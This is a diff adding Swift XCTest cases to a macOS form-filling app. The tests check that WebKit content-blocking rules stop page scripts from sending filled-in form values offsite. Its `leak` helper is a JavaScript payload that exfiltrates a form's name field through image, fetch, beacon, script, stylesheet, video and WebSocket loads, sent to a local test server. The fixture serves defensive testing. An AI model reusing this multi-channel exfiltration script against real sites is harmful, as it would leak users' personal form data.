@@ -1,6 +1,8 @@
 import AppKit
 @testable import Parabellum
+import Network
 import ParabellumKit
+import WebKit
 import XCTest
 
 /// The form runner against local pages served under a reserved `.example` address: nothing reaches a network.
@@ -169,8 +171,116 @@ final class FormRunnerTests: XCTestCase {
         XCTAssertFalse(result(runner).submitted)
     }
 
+    private func leak(_ port: UInt16) -> String {
+        """
+        (() => { const u = 'http://127.0.0.1:\(port)/';
+        new Image().src = u + 'img?' + f.name.value;
+        fetch(u + 'fetch', { method: 'POST', mode: 'no-cors', body: 'x' }).catch(() => {});
+        navigator.sendBeacon(u + 'beacon', 'x');
+        for (const [t, a] of [['script', 'src'], ['link', 'href'], ['video', 'src']]) {
+          const e = document.createElement(t); e[a] = u + t; if (t === 'link') e.rel = 'stylesheet';
+          document.body.appendChild(e); }
+        try { new WebSocket('ws://127.0.0.1:\(port)/ws'); } catch (e) {} })();
+        """
+    }
+
+    /// Each kind of load, from an http page (WebKit itself stops most of them from an https one): all reach
+    /// the local server without the rules, none with them.
+    func testRulesStopEveryKindOfLoad() async throws {
+        let server = try await HitCounter.start()
+        defer { server.stop() }
+        let json = try XCTUnwrap(FormBlocklist.rules(origins: [Self.origin]))
+        for blocked in [false, true] {
+            server.reset()
+            let config = WKWebViewConfiguration()
+            config.websiteDataStore = .nonPersistent()
+            if blocked {
+                let list = try await WKContentRuleListStore.default().compileContentRuleList(forIdentifier: "test", encodedContentRuleList: json)
+                config.userContentController.add(try XCTUnwrap(list))
+            }
+            let view = WKWebView(frame: NSRect(x: 0, y: 0, width: 800, height: 600), configuration: config)
+            view.loadHTMLString(page(script: leak(server.port)), baseURL: URL(string: "http://page.example/"))
+            try await Task.sleep(nanoseconds: 1_500_000_000)
+            let kinds = Set(server.paths.map { String($0.dropFirst().prefix { $0 != "?" }) })
+            if blocked {
+                XCTAssertEqual(kinds, [])
+            } else {
+                // `video` usually comes too, but its loading may be put off.
+                XCTAssertTrue(kinds.isSuperset(of: ["img", "fetch", "beacon", "script", "link", "ws"]), "\(kinds)")
+            }
+        }
+    }
+
+    /// The runner installs the rules: a script of the page cannot send the filled name away.
+    func testRunnerKeepsFilledValuesOnTheSite() async throws {
+        let server = try await HitCounter.start()
+        defer { server.stop() }
+        let runner = FormRunner(plan: plan())
+        defer { runner.close() }
+        let script = leak(server.port)
+        try await runner.prepare(html: page(script: script + "gdpr.addEventListener('change', () => { \(script) });" + Self.succeed))
+        try await Task.sleep(nanoseconds: 1_000_000_000)
+        XCTAssertEqual(server.paths, [])
+        XCTAssertNil(runner.offsite)
+        // The form itself still works.
+        try await runner.submit()
+        XCTAssertTrue(result(runner).successTextSeen)
+    }
+
+    func testFormsThatNeedAnotherSiteAreLeftToTheUser() async {
+        var got = await problem(page(extra: "<div class=g-recaptcha data-sitekey=k></div>"))
+        XCTAssertEqual(got, .page(.captcha))
+        got = await problem(page(outside: "<script src=https://js.hcaptcha.com/1/api.js></script>"))
+        XCTAssertEqual(got, .page(.captcha))
+        // A form built by another site's script never appears.
+        got = await problem("<script src=https://forms.vendor.example/embed.js></script>")
+        XCTAssertEqual(got, .page(.blocked("https://forms.vendor.example")))
+        // A tracker the form does not need changes nothing.
+        got = await problem(page(outside: "<script src=https://tracker.example/t.js></script>"))
+        XCTAssertNil(got)
+    }
+
     func testPlanOutsideItsOriginsIsNotLoaded() async {
         let got = await problem(page(), plan(url: "https://www.acme.example/rgpd"))
         XCTAssertEqual(got, .offsite)
+    }
+}
+
+/// Local HTTP server that only notes the path of each request.
+private final class HitCounter: @unchecked Sendable {
+    private let listener: NWListener
+    private let queue = DispatchQueue(label: "hits")
+    private var seen: [String] = []
+
+    var port: UInt16 { listener.port?.rawValue ?? 0 }
+    var paths: [String] { queue.sync { seen.sorted() } }
+    func reset() { queue.sync { seen = [] } }
+    func stop() { listener.cancel() }
+
+    private init() throws {
+        let parameters = NWParameters.tcp
+        parameters.requiredLocalEndpoint = .hostPort(host: "127.0.0.1", port: .any)
+        listener = try NWListener(using: parameters)
+    }
+
+    static func start() async throws -> HitCounter {
+        let counter = try HitCounter()
+        counter.listener.newConnectionHandler = { [weak counter] connection in
+            guard let counter else { return }
+            connection.start(queue: counter.queue)
+            connection.receive(minimumIncompleteLength: 1, maximumLength: 4096) { data, _, _, _ in
+                let line = String(decoding: data ?? Data(), as: UTF8.self).split(separator: " ")
+                counter.seen.append(line.count > 1 ? String(line[1]) : "?")
+                connection.send(
+                    content: Data("HTTP/1.1 200 OK\r\nContent-Length: 0\r\nConnection: close\r\n\r\n".utf8),
+                    completion: .contentProcessed { _ in connection.cancel() }
+                )
+            }
+        }
+        counter.listener.start(queue: counter.queue)
+        for _ in 0 ..< 100 where counter.port == 0 {
+            try await Task.sleep(nanoseconds: 20_000_000)
+        }
+        return counter
     }
 }
